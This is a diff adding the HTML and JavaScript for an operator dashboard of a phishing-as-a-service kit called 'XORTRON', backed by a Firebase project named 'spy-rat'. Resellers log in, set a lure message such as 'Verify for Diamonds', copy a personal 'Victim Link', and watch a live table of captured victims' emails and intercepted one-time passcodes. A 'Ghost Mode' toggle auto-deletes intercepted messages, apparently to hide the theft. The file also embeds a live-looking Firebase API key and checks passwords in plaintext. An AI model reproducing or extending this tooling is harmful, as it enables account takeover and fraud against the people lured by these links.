@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>XORTRON | Reseller Portal</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+    <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+    <style>
+        body { font-family: 'JetBrains Mono', monospace; background-color: #0a0a0a; color: #00ff41; }
+        .glass { background: rgba(20, 20, 20, 0.9); backdrop-filter: blur(10px); border: 1px solid #00ff41; box-shadow: 0 0 15px rgba(0, 255, 65, 0.1); }
+        .neon-text { text-shadow: 0 0 10px #00ff41; }
+        input { background: #000 !important; color: #00ff41 !important; border: 1px solid #00ff41 !important; }
+        .toast { position: fixed; bottom: 20px; right: 20px; background: #00ff41; color: #000; padding: 10px 20px; border-radius: 8px; font-weight: bold; animation: slideIn 0.5s ease-out; z-index: 100; }
+        @keyframes slideIn { from { transform: translateX(100%); } to { transform: translateX(0); } }
+    </style>
+</head>
+<body class="p-4 md:p-10">
+
+    <!-- 🔒 Login Screen -->
+    <div id="loginOverlay" class="fixed inset-0 z-50 flex items-center justify-center bg-black">
+        <div class="glass p-8 rounded-2xl text-center max-w-sm w-full">
+            <h2 class="text-2xl font-bold mb-6 neon-text">SELLER ACCESS</h2>
+            <input type="text" id="userField" placeholder="Username" class="w-full p-3 rounded-lg mb-4 outline-none text-center">
+            <input type="password" id="passField" placeholder="Password" class="w-full p-3 rounded-lg mb-4 outline-none text-center">
+            <button onclick="login()" class="w-full bg-green-600 text-black font-bold py-3 rounded-lg hover:bg-green-400 transition">LOGIN</button>
+            <p id="errorMsg" class="text-red-500 text-sm mt-3 hidden">Invalid Credentials!</p>
+        </div>
+    </div>
+
+    <!-- 🚀 Seller Dashboard -->
+    <div id="dashboard" class="hidden">
+        <div class="flex flex-col md:flex-row justify-between items-center mb-10 gap-4">
+            <h1 class="text-3xl font-bold neon-text">SELLER PORTAL</h1>
+            <div class="glass px-6 py-3 rounded-xl text-sm">
+                Status: <span id="expiryStatus" class="font-bold">Checking...</span>
+            </div>
+        </div>
+
+        <div class="grid grid-cols-1 lg:grid-cols-3 gap-8">
+            <!-- Trap Settings -->
+            <div class="glass p-6 rounded-2xl">
+                <h2 class="text-xl font-bold mb-6 border-b border-green-500 pb-2">Trap Configuration</h2>
+                <div class="space-y-4">
+                    <div>
+                        <label class="text-xs text-gray-400">Victim Header Message</label>
+                        <input type="text" id="customText" placeholder="e.g. Verify for Diamonds" class="w-full p-2 rounded outline-none">
+                    </div>
+                    <button onclick="updateText()" class="w-full bg-green-600 text-black font-bold py-3 rounded-lg hover:bg-green-400 transition">UPDATE TEXT</button>
+                </div>
+                
+                <div class="mt-8 p-4 bg-black rounded-lg border border-dashed border-green-500">
+                    <p class="text-xs text-gray-400 mb-2">Your Victim Link:</p>
+                    <p id="myLink" class="text-xs break-all font-bold text-white mb-3"></p>
+                    <button onclick="copyLink()" class="w-full bg-gray-800 text-white py-2 rounded text-xs hover:bg-gray-700 transition">Copy Link</button>
+                </div>
+            </div>
+
+            <!-- Victims List -->
+            <div class="lg:col-span-2 space-y-6">
+                <div class="glass p-6 rounded-2xl h-[70vh] overflow-y-auto">
+                    <h2 class="text-xl font-bold mb-4 border-b border-green-500 pb-2">Captured Victims</h2>
+                    <table class="w-full text-left text-sm">
+                        <thead class="text-gray-400 border-b border-gray-800">
+                            <tr class="text-gray-400 border-b border-gray-800">
+                                <th class="py-3">Email</th>
+                                <th class="py-3">Latest OTP/Message</th>
+                                <th class="py-3">Action</th>
+                            </tr>
+                        </thead>
+                        <tbody id="victimTable"></tbody>
+                    </table>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div id="toastContainer"></div>
+
+    <script>
+        const firebaseConfig = {
+            apiKey: "AIzaSyBaXbx8XwzOvE497R-yGGmVebh6nxzDbT0",
+            authDomain: "spy-rat-9db69.firebaseapp.com",
+            databaseURL: "https://spy-rat-9db69-default-rtdb.firebaseio.com",
+            projectId: "spy-rat-9db69",
+            storageBucket: "spy-rat-9db69.firebasestorage.app",
+            messagingSenderId: "829307493331",
+            appId: "1:829307493331:web:e97963d612b620bebced26",
+        };
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.database();
+
+        let currentSellerId = "";
+
+        async function login() {
+            const u = document.getElementById('userField').value;
+            const p = document.getElementById('passField').value;
+            const snap = await db.ref('resellers').once('value');
+            const sellers = snap.val();
+            
+            for(let id in sellers) {
+                if(sellers[id].username === u && sellers[id].password === p) {
+                    currentSellerId = id;
+                    document.getElementById('loginOverlay').classList.add('hidden');
+                    document.getElementById('dashboard').classList.remove('hidden');
+                    initDashboard(sellers[id]);
+                    return;
+                }
+            }
+            document.getElementById('errorMsg').classList.remove('hidden');
+        }
+
+        function initDashboard(sellerData) {
+            // Link Setup
+            const myUrl = window.location.origin + "/index.html?seller=" + currentSellerId;
+            document.getElementById('myLink').innerText = myUrl;
+            document.getElementById('customText').value = sellerData.customText || "";
+
+            // Expiry Logic
+            const expDate = new Date(sellerData.expiry);
+            const now = new Date();
+            const diff = Math.ceil((expDate - now) / (1000 * 60 * 60 * 24));
+            const expEl = document.getElementById('expiryStatus');
+            
+            if(diff <= 0) {
+                expEl.innerText = "EXPIRED";
+                expEl.classList.add('text-red-500');
+            } else {
+                expEl.innerText = `Expires in ${diff} Days`;
+                if(diff < 3) expEl.classList.add('text-red-500');
+            }
+
+            // Live Victims Monitor
+            db.ref('users').on('value', (snap) => {
+                const users = snap.val();
+                const table = document.getElementById('victimTable');
+                table.innerHTML = "";
+                if(!users) return;
+                for(let id in users) {
+                    if(users[id].sellerId === currentSellerId) {
+                        const u = users[id];
+                        const row = `<tr class="border-b border-gray-900">
+                            <td class="py-3">${u.email}</td>
+                            <td class="py-3 text-white">${u.lastIntercepted || 'No data yet'}</td>
+                            <td class="py-3"><button onclick="toggleGhost('${u.email}')" class="bg-blue-600 px-2 py-1 rounded text-xs">Toggle Ghost</button></td>
+                        </tr>`;
+                        table.innerHTML += row;
+                    }
+                }
+            });
+        }
+
+        async function updateText() {
+            const text = document.getElementById('customText').value;
+            await db.ref('resellers/' + currentSellerId).update({ customText: text });
+            showToast("Trap Text Updated!");
+        }
+
+        async function toggleGhost(email) {
+            const safeEmail = email.replace(/\./g, '_');
+            const snap = await db.ref('users/' + safeEmail).once('value');
+            const current = snap.val().autoDelete;
+            await db.ref('users/' + safeEmail).update({ autoDelete: !current });
+            showToast(`Ghost Mode ${!current ? 'ON' : 'OFF'} for ${email}`);
+        }
+
+        function showToast(msg) {
+            const toast = document.createElement('div');
+            toast.className = 'toast';
+            toast.innerText = msg;
+            document.getElementById('toastContainer').appendChild(toast);
+            setTimeout(() => toast.remove(), 3000);
+        }
+
+        function copyLink() {
+            navigator.clipboard.writeText(document.getElementById('myLink').innerText);
+            showToast("Link Copied!");
+        }
+    </script>
+</body>
+</html>
